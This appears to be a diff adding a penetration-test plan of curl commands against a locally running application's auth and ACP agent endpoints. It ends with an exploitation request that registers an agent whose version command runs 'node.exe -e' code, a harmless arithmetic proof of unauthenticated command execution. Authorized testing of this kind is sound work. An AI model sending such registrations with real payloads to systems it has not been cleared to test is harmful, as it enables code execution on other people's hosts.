@@ -1,0 +1,30 @@
+[
+  {
+    "tool": "curl",
+    "command": "curl -sS -I --connect-timeout 5 --max-time 20 http://127.0.0.1:20128/",
+    "reason": "Record the existing application's root headers and redirect without following it.",
+    "enabled": true,
+    "phase": "recon"
+  },
+  {
+    "tool": "curl",
+    "command": "curl -sS -i --connect-timeout 5 --max-time 20 http://127.0.0.1:20128/api/auth/status",
+    "reason": "Record the unauthenticated caller's session status without supplying cookies or keys.",
+    "enabled": true,
+    "phase": "recon"
+  },
+  {
+    "tool": "curl",
+    "command": "curl -sS -i --connect-timeout 5 --max-time 20 http://127.0.0.1:20128/api/acp/agents",
+    "reason": "Record the ACP management boundary for this same-host anonymous caller. Omit existing agent definitions from shared exports if returned.",
+    "enabled": true,
+    "phase": "recon"
+  },
+  {
+    "tool": "curl",
+    "command": "curl -sS -i --connect-timeout 5 --max-time 20 --json '{\"id\":\"rt-omni-arithmetic-20261111\",\"name\":\"RT controlled arithmetic proof\",\"binary\":\"node.exe\",\"versionCommand\":\"node.exe -e \\\"console.log(617*19)\\\"\",\"providerAlias\":\"rt-controlled-proof\",\"spawnArgs\":[],\"protocol\":\"stdio\"}' http://127.0.0.1:20128/api/acp/agents",
+    "reason": "Review and approve once only after the baseline and cleanup control are established. Test whether the version probe returns derived arithmetic output 11723. Preserve a denial; do not change authentication. An accepted registration may persist this unique agent, which must be removed through the supported application control. Automatic verified status requires independent evidence.",
+    "enabled": true,
+    "phase": "exploitation"
+  }
+]
